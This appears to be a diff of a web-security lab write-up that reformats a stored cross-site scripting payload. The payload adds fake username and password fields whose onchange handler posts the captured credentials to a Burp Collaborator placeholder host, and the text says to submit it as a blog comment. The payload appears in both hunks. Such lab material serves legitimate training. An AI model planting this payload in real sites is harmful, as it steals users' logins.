@@ -77,13 +77,12 @@ Replace `BURP-COLLABORATOR-SUBDOMAIN` with your generated Collaborator subdomain
 
 ```html
 <input name=username id=username>
-<input type=password name=password
-onchange="if(this.value.length)
-fetch('https://BURP-COLLABORATOR-SUBDOMAIN',{
-    method:'POST',
-    mode:'no-cors',
-    body:username.value+':'+this.value
+<input type=password name=password onchange="if(this.value.length)fetch('https://BURP-COLLABORATOR-SUBDOMAIN',{
+method:'POST',
+mode: 'no-cors',
+body:username.value+':'+this.value
 });">
+
 ```
 
 Submit this payload as a blog comment.
@@ -133,13 +132,12 @@ Complete payload:
 
 ```html
 <input name=username id=username>
-<input type=password name=password
-onchange="if(this.value.length)
-fetch('https://BURP-COLLABORATOR-SUBDOMAIN',{
-    method:'POST',
-    mode:'no-cors',
-    body:username.value+':'+this.value
+<input type=password name=password onchange="if(this.value.length)fetch('https://BURP-COLLABORATOR-SUBDOMAIN',{
+method:'POST',
+mode: 'no-cors',
+body:username.value+':'+this.value
 });">
+
 ```
 
 ### 1. Username Input
